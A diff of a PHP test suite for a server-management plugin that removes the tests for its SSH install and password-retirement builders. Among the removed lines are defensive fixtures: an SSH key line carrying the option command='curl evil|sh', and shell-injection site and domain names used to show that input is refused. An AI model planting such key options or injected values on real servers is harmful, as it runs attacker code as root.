@@ -113,9 +113,9 @@ function jcb_space(ManagedNode $node, int $target_id): StorageSpace {
 }
 
 // The fixture address gets its placement record here, once, registered for
-// cleanup. build_install_node mints one for the first container it places at
-// an address that has none, and a row minted mid-test is never registered, so
-// it outlived the run as a 192.0.2.10 host on the dashboard. Every later
+// cleanup. A builder that places a container mints one at an address that has
+// none, and a row minted mid-test is never registered, so it outlived the run
+// as a 192.0.2.10 host on the dashboard. Every later
 // container at the address links to this row (oldest live row wins), and a
 // leaked row from an earlier run is the one linked and reclaimed.
 $fixture_host = ManagedHost::ensure_for_node(jcb_node());
@@ -289,143 +289,17 @@ check(strpos((string)json_encode($del_built), '/backups/') === false,
 	'no path crosses to the node');
 
 // ---------------------------------------------------------------------------
-section('The bootstrap is one SSH session (specs/ssh_single_bootstrap.md)');
+section('No install over SSH: the release stream, and the builders that are gone');
 
-// install_node is the ONE reach the plane makes over SSH in a machine's life.
-// It fetches the release and runs install.sh, which installs the host agent,
-// creates the site, writes the universal proxy vhost, tries for a certificate
-// and arms the host's own retry timer. Nothing after it opens SSH: no verify
-// round trip, no proxy step, no cleanup, no user switch.
-function jcb_ssh_steps($steps) {
-	return array_values(array_filter($steps, function ($s) { return ($s['type'] ?? '') === 'ssh'; }));
-}
-function jcb_step_types($steps) {
-	return array_values(array_unique(array_map(function ($s) { return $s['type'] ?? '?'; }, $steps)));
-}
-
-$boot_target = jcb_node(array('mgn_web_root' => '/var/www/html/bootsite/public_html',
-	'mgn_site_url' => 'https://boot.example.com'));
-$boot_steps = JobCommandBuilder::build_install_node($boot_target, array(
-	'mode' => 'fresh', 'sitename' => 'bootsite', 'domain' => 'boot.example.com', 'docker_mode' => 'docker'));
-$boot_ssh = jcb_ssh_steps($boot_steps);
-check(count($boot_ssh) === 1, 'a fresh docker install is exactly one ssh step', count($boot_ssh) . ' ssh steps');
-check(jcb_step_types($boot_steps) === array('local', 'ssh'),
-	'the only other step is the local release pre-flight', implode(',', jcb_step_types($boot_steps)));
-foreach ($boot_steps as $st) {
-	check(empty($st['teardown']), 'the bootstrap has no teardown — there is no later session to clean up in');
-}
-$boot_cmd = $boot_ssh[0]['cmd'];
-check(strpos($boot_cmd, "install.sh -y -q docker --management-node='https://") !== false,
-	'the session installs Docker and the host agent, which asks to join this plane', $boot_cmd);
-check(strpos($boot_cmd, "--node-name='bootsite-host'") !== false,
-	'the host agent is named for the pending list');
-check(strpos($boot_cmd, "install.sh -y -q site --docker 'bootsite' - 'boot.example.com' '") !== false,
-	'then creates the site container', $boot_cmd);
-check(strpos($boot_cmd, "--enable-agent --management-node='https://") !== false,
-	'and the site\'s own agent asks to join too');
-check(preg_match("#--management-node=('https://[^']+') --upgrade-server=\\1#", $boot_cmd) === 1,
-	'the site installs from, and upgrades from, the plane whose release it fetched — not the getjoinery.com default', $boot_cmd);
-check(strpos($boot_cmd, '--no-ssl') === false,
-	'no --no-ssl: install.sh writes the universal vhost and arms the certificate retry itself');
-check(strpos($boot_cmd, 'manage_domain.sh') === false, 'no separate proxy step');
-check(strpos($boot_cmd, 'user1') === false && strpos($boot_cmd, 'authorized_keys') === false,
-	'no login is prepared for a next session, because there is none');
-check(strpos($boot_cmd, 'sudo ') === false, 'nothing is sudo-wrapped: the bootstrap runs as root');
-check(strpos($boot_cmd, 'INSTALL_SUCCESS') !== false && strpos($boot_cmd, 'set -eo pipefail') === 0,
-	'INSTALL_SUCCESS is printed only past the last line, under set -e');
-check(strpos($boot_cmd, 'rm -rf /opt/joinery-install/') !== false
-	&& substr_count($boot_cmd, 'rm -rf') === 1,
-	'the extracted release is replaced on the way in and never deleted on the way out');
-$boot_target->load();
-check($boot_target->get('mgn_container_name') === 'bootsite',
-	'the container name is the site name this plane chose, recorded at build time');
-check((int)$boot_target->get('mgn_port') >= 8080, 'the published port is allocated and recorded');
-
-// Clone is retired (site_copy.md WP9): a site on a new server is a copy.
-$old_target = jcb_node(array('mgn_web_root' => '/var/www/html/oldclone/public_html',
-	'mgn_site_url' => 'https://oldclone.example.com'));
-$threw = false;
-try {
-	JobCommandBuilder::build_install_node($old_target, array('mode' => 'from_backup', 'sitename' => 'oldclone',
-		'domain' => 'oldclone.example.com', 'docker_mode' => 'docker'));
-} catch (Exception $e) { $threw = true; }
-check($threw, 'install_node refuses the retired from_backup mode');
-
-list($in, $why_not) = InstallJobExecutor::step_stdin('admin_password', array('admin_password' => 'pw-2'));
-check($why_not === '' && $in === "pw-2\n", 'a single name as a string still works (jobs stored before the list)');
-list($in, $why_not) = InstallJobExecutor::step_stdin(array('clone_key'), array('clone_key' => 'x'));
-check($in === null && strpos($why_not, "unknown stdin source 'clone_key'") !== false,
-	'a retired clone\'s stdin name is refused by name, so an old clone job cannot be re-run');
-list($in, $why_not) = InstallJobExecutor::step_stdin(array('root_password'), array());
-check($in === null && strpos($why_not, "unknown stdin source 'root_password'") !== false, 'an unknown name is refused by name');
+// A server this management node makes installs itself from its first boot
+// (SiteRolloutPayload; site_rollout_payload_test covers the script). What the
+// install shared with the builders stays here.
 require_once(PathHelper::getIncludePath('plugins/server_manager/includes/SmSecretRedactor.php'));
 $old_key = bin2hex(random_bytes(24));
 $old_style = "./install.sh -y -q site --docker 'oldclone' - 'oldclone.example.com' --clone-key='" . $old_key . "'";
 $shown = SmSecretRedactor::redact($old_style);
 check(strpos($shown, $old_key) === false && strpos($shown, '--clone-key=') !== false,
 	'a clone command stored on this plane is still redacted on display', substr($shown, strpos($shown, '--clone-key='), 40));
-
-// A bare instance is the docker half alone: a host agent, no site, and the
-// machine's node takes the site name.
-$bare_target = jcb_node(array());
-$bare_steps = JobCommandBuilder::build_install_node($bare_target, array(
-	'mode' => 'bare', 'sitename' => 'relayshard', 'docker_mode' => 'docker'));
-$bare_cmd = jcb_ssh_steps($bare_steps)[0]['cmd'];
-check(strpos($bare_cmd, "install.sh -y -q docker --management-node=") !== false
-	&& strpos($bare_cmd, "--node-name='relayshard'") !== false,
-	'a bare instance installs the host agent under the node\'s own name');
-check(strpos($bare_cmd, "--node-name='relayshard' --keep-root-login") !== false,
-	'install.sh docker keeps root login: this plane logs in with the root password again', $bare_cmd);
-check(strpos($bare_cmd, 'install.sh -y -q site') === false, 'and no site');
-$bare_target->load();
-check((string)$bare_target->get('mgn_container_name') === '', 'a bare node is not given a container name');
-check(strpos($bare_cmd, '--site-engine') === false && strpos($bare_cmd, '--multi-tenant') === false,
-	'a plain bare instance is not made a multi-tenant host');
-$starter_steps = JobCommandBuilder::build_install_node(jcb_node(array()), array(
-	'mode' => 'bare', 'sitename' => 'starterhost', 'docker_mode' => 'docker', 'starter_host' => true));
-$starter_cmd = jcb_ssh_steps($starter_steps)[0]['cmd'];
-check(strpos($starter_cmd, 'install.sh -y -q docker --management-node=') !== false
-		&& strpos($starter_cmd, ' --site-engine --multi-tenant') !== false
-		&& strpos($starter_cmd, 'install.sh -y -q site') === false,
-	'a starter host installs the docker host on the site container engine, walled, with no site', $starter_cmd);
-
-// Bare metal: install.sh server (which hardens SSH — this session survives it,
-// and there is no next one), then the site whose agent is the machine\'s.
-$metal_target = jcb_node(array('mgn_web_root' => '/var/www/html/metalsite/public_html',
-	'mgn_site_url' => 'https://metal.example.com'));
-$metal_cmd = jcb_ssh_steps(JobCommandBuilder::build_install_node($metal_target, array(
-	'mode' => 'fresh', 'sitename' => 'metalsite', 'domain' => 'metal.example.com',
-	'docker_mode' => 'bare-metal')))[0]['cmd'];
-check(strpos($metal_cmd, './install.sh -y -q server --keep-root-login') !== false, 'bare metal runs install.sh server when prerequisites are missing, keeping root login', $metal_cmd);
-check(strpos($metal_cmd, "install.sh -y -q site --bare-metal 'metalsite' \$PWF 'metal.example.com' --enable-agent") !== false,
-	'then the site, handed the postgres password file only when its installer needs one ($PWF)', $metal_cmd);
-check(strpos($metal_cmd, 'grep -q "peer map=joinery_admin" install.sh') !== false
-	&& preg_match('/if \[ "\$PEER" = 0 \]; then POSTGRES_PASSWORD=/', $metal_cmd) === 1,
-	'a password is made only for an install.sh that does not sign root in by peer', $metal_cmd);
-check(strpos($metal_cmd, 'install.sh -y -q docker') === false, 'and no Docker');
-check(preg_match("#--management-node=('https://[^']+') --upgrade-server=\\1#", $metal_cmd) === 1,
-	'bare metal too installs and upgrades from this plane', $metal_cmd);
-
-// The beta's emergency root access (beta_break_glass_root_access 4.1): the
-// caller says the box may be kept, and the site line offers the checkbox.
-check(strpos($boot_cmd, '--beta-root-access') === false && strpos($metal_cmd, '--beta-root-access') === false,
-	'an install not marked beta_root_access offers no root access checkbox');
-$beta_boot = jcb_ssh_steps(JobCommandBuilder::build_install_node($boot_target, array(
-	'mode' => 'fresh', 'sitename' => 'bootsite', 'domain' => 'boot.example.com', 'docker_mode' => 'docker',
-	'beta_root_access' => true)))[0]['cmd'];
-check(preg_match("#install\\.sh -y -q site --docker [^\n]*--beta-root-access#", $beta_boot) === 1
-	&& preg_match("#install\\.sh -y -q docker [^\n]*--beta-root-access#", $beta_boot) === 0,
-	'a docker install marked beta_root_access passes --beta-root-access to install.sh site only', $beta_boot);
-$beta_metal = jcb_ssh_steps(JobCommandBuilder::build_install_node($metal_target, array(
-	'mode' => 'fresh', 'sitename' => 'metalsite', 'domain' => 'metal.example.com', 'docker_mode' => 'bare-metal',
-	'beta_root_access' => true)))[0]['cmd'];
-check(preg_match("#install\\.sh -y -q site --bare-metal [^\n]*--beta-root-access#", $beta_metal) === 1,
-	'and so does a bare-metal one', $beta_metal);
-$beta_copy = jcb_ssh_steps(JobCommandBuilder::build_install_node($metal_target, array(
-	'mode' => 'copy', 'sitename' => 'metalsite', 'domain' => 'metal.example.com', 'docker_mode' => 'bare-metal',
-	'copy_of' => 417, 'copy_of_key' => base64_encode(str_repeat("\x0c", 32)), 'release' => '0.8.496',
-	'beta_root_access' => true)))[0]['cmd'];
-check(strpos($beta_copy, '--beta-root-access') === false, 'a copy never offers it: its settings are its source\'s', $beta_copy);
 
 // B38: a plane that serves no releases (built from one, never published from)
 // sends its servers to where it takes its own; one that publishes keeps them.
@@ -442,31 +316,11 @@ check(ReleaseStream::choose($p, false, false, '', false) === $p && ReleaseStream
 	'with no upstream (or as the origin) it stays the plane, and the preflight says what is missing');
 check(ReleaseStream::serves_releases() === (count(glob(PathHelper::getSiteRoot() . '/static_files/joinery-core-*.tar.gz') ?: array()) > 0),
 	'serves_releases reads this site\'s own published archives');
-check(strpos($metal_cmd, 'grep dbpassword') === false,
-	'no password is harvested from another site\'s config — a machine this plane creates has none');
-check(strpos($metal_cmd, "test -n \"\$POSTGRES_PASSWORD\"") !== false && strpos($metal_cmd, 'export POSTGRES_PASSWORD;') !== false,
-	'a failed password generation fails the session rather than being masked by export');
-
-// Refusals: every value that becomes a name on the target is a shape.
-foreach (array(
-	'a shell sitename'      => array('sitename' => $PAYLOAD, 'domain' => 'x.example.com', 'docker_mode' => 'docker'),
-	'an uppercase sitename' => array('sitename' => 'MySite', 'domain' => 'x.example.com', 'docker_mode' => 'docker'),
-	'a one-letter sitename (Docker takes no such container name)' => array('sitename' => 'a', 'domain' => 'x.example.com', 'docker_mode' => 'docker'),
-	'a shell domain'        => array('sitename' => 'site', 'domain' => $SUBSHELL, 'docker_mode' => 'docker'),
-	'no domain'             => array('sitename' => 'site', 'domain' => '', 'docker_mode' => 'docker'),
-	'an unknown docker_mode'=> array('sitename' => 'site', 'domain' => 'x.example.com', 'docker_mode' => 'kvm'),
-	'bare on bare metal'    => array('mode' => 'bare', 'sitename' => 'site', 'docker_mode' => 'bare-metal'),
-	'an unknown mode'       => array('mode' => 'restore', 'sitename' => 'site', 'domain' => 'x.example.com', 'docker_mode' => 'docker'),
-) as $why => $params) {
-	$threw = false;
-	try { JobCommandBuilder::build_install_node(jcb_node(array()), array_merge(array('mode' => 'fresh'), $params)); }
-	catch (Exception $e) { $threw = true; }
-	check($threw, 'install_node refuses ' . $why);
-}
 
 // The builders SSH used to own are gone, not stubbed.
 foreach (array('build_provision_ssl', 'build_enable_agent', 'build_discover_nodes', 'ssh_prefix',
-	'proto_patch_cmd', 'sudo_prefix', 'get_db_credentials_script') as $gone) {
+	'proto_patch_cmd', 'sudo_prefix', 'get_db_credentials_script', 'build_install_node', 'build_retire_install_password',
+	'keep_root_login_flag') as $gone) {
 	check(!method_exists('JobCommandBuilder', $gone), $gone . ' no longer exists');
 }
 
@@ -771,25 +625,8 @@ foreach (array('--no-pre-restore-dump', '--pre-restore-dump-dir') as $dead_flag)
 
 section('Teardown phase: scratch is torn down, deliverables are not');
 
-// Steps flagged 'teardown' run on every exit. Nothing in the SSH surface that
-// remains emits one: the bootstrap keeps what it extracts, and the relay
-// builders carry their own cleanup inline.
-
-// The bootstrap has no scratch to tear down: the extracted release stays on
-// the machine on purpose (the deferred-SSL timer may run its setup_ssl.sh
-// until the host agent's bundle lands), and there is no later session to
-// delete anything in. So the audit here is that install_node emits NO
-// teardown step, rather than that every scratch path has one.
-$docker_target = jcb_node(array(
-	'mgn_web_root' => '/var/www/html/docksite/public_html',
-	'mgn_site_url' => 'https://docksite.example.com'));
-$install_teardown = 0;
-foreach (JobCommandBuilder::build_install_node($docker_target, array(
-	'mode' => 'fresh', 'sitename' => 'freshsite', 'domain' => 'fresh.example.com',
-	'docker_mode' => 'docker')) as $step) {
-	if (!empty($step['teardown'])) { $install_teardown++; }
-}
-check($install_teardown === 0, 'install_node emits no teardown step');
+// Steps flagged 'teardown' run on every exit. Nothing emits one: no builder
+// returns a step list any more.
 
 // Rule 2 (deliverables): a publish is a job of the management node's OWN agent
 // — the plane paired to itself — and it carries exactly the version and the
@@ -881,23 +718,6 @@ $bkt->set('bkt_bucket', 'harness-test-bucket');
 $bkt->set('bkt_credentials', json_encode(array('key_id' => 'k', 'application_key' => 'a')));
 $bkt->save();
 harness_register_row('bkt_backup_targets', 'bkt_backup_target_id', $bkt->key);
-
-// The installer directory is per-job, so two installs on one machine never
-// extract over each other.
-$fresh_a = jcb_cmds(JobCommandBuilder::build_install_node($docker_target, array(
-	'mode' => 'fresh', 'sitename' => 'freshsite', 'domain' => 'fresh.example.com',
-	'docker_mode' => 'bare-metal')));
-check(preg_match('#/opt/joinery-install/[a-f0-9]{12}#', $fresh_a) === 1,
-	'the installer directory carries the per-job transfer id');
-check(strpos($fresh_a, '/tmp/joinery_install') === false,
-	'nothing lands under /tmp, which Ubuntu empties at boot');
-$fresh_b = jcb_cmds(JobCommandBuilder::build_install_node($docker_target, array(
-	'mode' => 'fresh', 'sitename' => 'freshsite', 'domain' => 'fresh.example.com',
-	'docker_mode' => 'bare-metal')));
-preg_match('#/opt/joinery-install/[a-f0-9]{12}#', $fresh_a, $ma);
-preg_match('#/opt/joinery-install/[a-f0-9]{12}#', $fresh_b, $mb);
-check(!empty($ma[0]) && !empty($mb[0]) && $ma[0] !== $mb[0],
-	'two installs never share an installer directory', ($ma[0] ?? '?') . ' vs ' . ($mb[0] ?? '?'));
 
 section('Backup key: resolved on the node, never sent from here');
 
@@ -1809,14 +1629,6 @@ harness_set_setting_mem('server_manager_outbound_conn_burst', ' ');
 harness_set_setting_mem('server_manager_outbound_open_conns', 'lots');
 check(JobCommandBuilder::outbound_install_flags() === ' --outbound-ceiling=150 --outbound-conn-rate=30 --outbound-set-by=plane',
 	'the plane\'s figures become install.sh flags, saying the plane set them; an empty one or one that is not a figure is left out', JobCommandBuilder::outbound_install_flags());
-$ol_metal_cmd = jcb_ssh_steps(JobCommandBuilder::build_install_node($metal_target, array(
-	'mode' => 'fresh', 'sitename' => 'metalsite', 'domain' => 'metal.example.com', 'docker_mode' => 'bare-metal')))[0]['cmd'];
-check(strpos($ol_metal_cmd, './install.sh -y -q server --keep-root-login --outbound-ceiling=150 --outbound-conn-rate=30 --outbound-set-by=plane;') !== false,
-	'install.sh server gets them', $ol_metal_cmd);
-$ol_boot_cmd = implode("\n", array_column(jcb_ssh_steps(JobCommandBuilder::build_install_node($boot_target, array(
-	'mode' => 'bare', 'sitename' => 'olboot', 'docker_mode' => 'docker'))), 'cmd'));
-check(preg_match("#install\\.sh -y -q docker --management-node=\\S+ --node-name='olboot' --keep-root-login --outbound-ceiling=150 --outbound-conn-rate=30 --outbound-set-by=plane#", $ol_boot_cmd) === 1,
-	'and install.sh docker', $ol_boot_cmd);
 harness_set_setting_mem('server_manager_outbound_ceiling_mbit', 'off');
 check(JobCommandBuilder::outbound_install_flags() === ' --outbound-ceiling=off --outbound-conn-rate=30 --outbound-set-by=plane', 'a ceiling of off is passed as off');
 foreach (array('server_manager_outbound_ceiling_mbit', 'server_manager_outbound_conn_rate', 'server_manager_outbound_conn_burst', 'server_manager_outbound_open_conns') as $ol_name) {
@@ -2001,93 +1813,26 @@ $builder_source = file_get_contents(PathHelper::getIncludePath(
 // The step types whose executor was the local queue. `api` is among them: the
 // management API itself is alive and this plane still probes it, but no JOB
 // travels over it any more.
-foreach (array('local', 'scp', 'api') as $dead_type) {
+foreach (array('local', 'scp', 'api', 'ssh') as $dead_type) {
 	$emitted = substr_count($builder_source, "'type' => '{$dead_type}'");
-	// install_node's one pre-flight is the exception the executor still runs.
-	$allowed = ($dead_type === 'local') ? 1 : 0;
-	check($emitted === $allowed,
-		"builders emit {$allowed} '{$dead_type}' step(s) — only what the install executor runs"
-		. " (found {$emitted})");
+	check($emitted === 0, "builders emit no '{$dead_type}' step (found {$emitted})");
 }
 
-// A step list under any other job type has no executor at all.
-$refused = false;
-try {
-	ManagementJob::createJob($api_node->key, 'check_status',
-		array(array('type' => 'local', 'label' => 'Orphan', 'cmd' => 'true')), null, null);
-} catch (Exception $e) {
-	$refused = strpos($e->getMessage(), 'nothing will run') !== false;
+// A step list has no executor at all, whatever its job type.
+foreach (array('check_status', 'install_node') as $orphan_type) {
+	$refused = false;
+	try {
+		ManagementJob::createJob($api_node->key, $orphan_type,
+			array(array('type' => 'local', 'label' => 'Orphan', 'cmd' => 'true')), null, null);
+	} catch (Exception $e) {
+		$refused = strpos($e->getMessage(), 'nothing will run') !== false;
+	}
+	check($refused, "createJob refuses a step list filed as {$orphan_type}");
 }
-check($refused,
-	'createJob refuses a step list for an operation the install executor does not claim');
 
-// And the bootstrap pair still gets through, in the status its executor claims.
-$boot = ManagementJob::createJob($api_node->key, 'install_node',
-	array(array('type' => 'local', 'label' => 'Pre-flight', 'cmd' => 'true')), null, null);
-harness_register_row('mjb_management_jobs', 'mjb_management_job_id', $boot->key);
-check($boot && $boot->get('mjb_status') === 'queued',
-	'a bootstrap job is still created, and starts queued for the install executor');
-
-section('retire_install_password: the verification cannot fail on a box that just retired');
-// Live on 2026-09-08 (keyless10, job 12833): the drop-in was written, ssh
-// restarted, password login WAS off — and the job still said "sshd still
-// accepts passwords", because `sshd -T | grep -q` under `set -o pipefail`
-// returns 141 when grep quits at its first match. The check reads sshd -T
-// once and tests the captured text with here-strings, never a pipe.
-$retire_node = jcb_node(array('mgn_agent_public_key' => base64_encode(str_repeat("\x0d", 32)), 'mgn_agent_primitives' => 'check_status'));
-$retire_steps = JobCommandBuilder::build_retire_install_password($retire_node);
-$retire_cmd = (string)($retire_steps[0]['cmd'] ?? '');
-check(($retire_steps[0]['type'] ?? '') === 'ssh' && strpos($retire_cmd, 'set -eo pipefail') === 0,
-	'the retirement is one ssh step under set -e and pipefail');
-check(strpos($retire_cmd, '/etc/ssh/sshd_config.d/00-joinery-agent-managed.conf') !== false
-	&& strpos($retire_cmd, "'PasswordAuthentication no'") !== false
-	&& strpos($retire_cmd, "'KbdInteractiveAuthentication no'") !== false,
-	'it writes the 00- drop-in turning password and keyboard-interactive login off');
-check(strpos($retire_cmd, 'cfg=$(sshd -T') !== false && preg_match('/sshd -T[^\n]*\| *grep/', $retire_cmd) !== 1,
-	'sshd -T is read once into a variable and never piped into grep', $retire_cmd);
-check(strpos($retire_cmd, '<<<"$cfg"') !== false && strpos($retire_cmd, 'INSTALL_PASSWORD_RETIRED') !== false,
-	'the verdict comes from here-string tests on the captured config');
-check(strpos($retire_cmd, 'RETIRE_FAILED=') !== false && strpos($retire_cmd, '--- where set:') !== false
-	&& strpos($retire_cmd, '/etc/ssh/sshd_config.d/*.conf') !== false,
-	'a failure prints the effective auth settings and every file that sets them');
-exec('bash -n ' . escapeshellarg('/dev/stdin') . ' <<\'JCB_RETIRE\'' . "\n" . $retire_cmd . "\nJCB_RETIRE\n", $retire_syntax_out, $retire_syntax_rc);
-check($retire_syntax_rc === 0, 'the generated script parses under bash -n', implode("\n", $retire_syntax_out));
-
-section('retire_install_password: root login is off unless keys are given (specs/site_copy.md WP15)');
-check(strpos($retire_cmd, "'PermitRootLogin no'") !== false && strpos($retire_cmd, '/root/.ssh') === false,
-	'no keys: root login is off and root\'s authorized_keys is not touched');
-$wp15_ed = 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIPyy+kqQ21YuiI+qWRCicmjdsq8hkABB6c3m50p31z4N jeremy@laptop';
-$wp15_hostile = 'command="curl evil|sh" ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIPyy+kqQ21YuiI+qWRCicmjdsq8hkABB6c3m50p31z4N x';
-$wp15_cmd = (string)(JobCommandBuilder::build_retire_install_password($retire_node, $wp15_ed . "\n" . $wp15_hostile . "\n# note\n\n")[0]['cmd'] ?? '');
-check(strpos($wp15_cmd, "'PermitRootLogin prohibit-password'") !== false && strpos($wp15_cmd, "authorized_keys") !== false,
-	'with keys: key login stays and the keys go to root\'s authorized_keys');
-check(strpos($wp15_cmd, base64_encode($wp15_ed . "\n")) !== false && strpos($wp15_cmd, 'curl evil') === false
-	&& strpos($wp15_cmd, base64_encode($wp15_hostile)) === false,
-	'the keys travel base64, and a line with options is never installed');
+section('Root keys: only a bare key is ever put on root');
 check(JobCommandBuilder::root_key_lines("ssh-rsa AAAB+/= c\nfrom=\"1.2.3.4\" ssh-rsa AAAB x\nnot a key") === array('ssh-rsa AAAB+/= c'),
 	'root_key_lines keeps bare keys only');
-exec('bash -n ' . escapeshellarg('/dev/stdin') . ' <<\'JCB_RETIRE2\'' . "\n" . $wp15_cmd . "\nJCB_RETIRE2\n", $wp15_out, $wp15_rc);
-check($wp15_rc === 0, 'the keyed script parses under bash -n', implode("\n", $wp15_out));
-
-// The key lines run for real against a scratch directory standing in for
-// /root/.ssh: a list of one key once wrote nothing (the last line had no
-// newline, and `read` dropped it) while the job reported success.
-$wp15_run = function ($keys) {
-	$dir = sys_get_temp_dir() . '/jcb_root_ssh_' . bin2hex(random_bytes(4));
-	$script = '';
-	foreach (explode("\n", (string)(JobCommandBuilder::build_retire_install_password(new ManagedNode(NULL), $keys)[0]['cmd'] ?? '')) as $line) {
-		if (strpos($line, 'sshd_config.d') !== false) { break; }
-		$script .= str_replace('/root/.ssh', $dir, $line) . "\n";
-	}
-	exec('bash -c ' . escapeshellarg($script) . ' 2>&1', $out, $rc);
-	$written = is_file($dir . '/authorized_keys') ? file($dir . '/authorized_keys', FILE_IGNORE_NEW_LINES) : array();
-	exec('rm -rf ' . escapeshellarg($dir));
-	return array($rc, $written);
-};
-$wp15_second = 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIHwB9w1bqf0m2YbqyS9W3E8lXk8zqNnS2P1ZgXo9oJ3x second@host';
-check($wp15_run($wp15_ed) === array(0, array($wp15_ed)), 'one key: it is written to root\'s authorized_keys');
-check($wp15_run($wp15_ed . "\n" . $wp15_second) === array(0, array($wp15_ed, $wp15_second)), 'two keys: both are written, the last one too');
-check($wp15_run($wp15_ed . "\n" . $wp15_ed) === array(0, array($wp15_ed)), 'a key given twice is written once');
 
 section('verify_backup: the same links as a Prepare, plus a level, and nothing destructive');
 
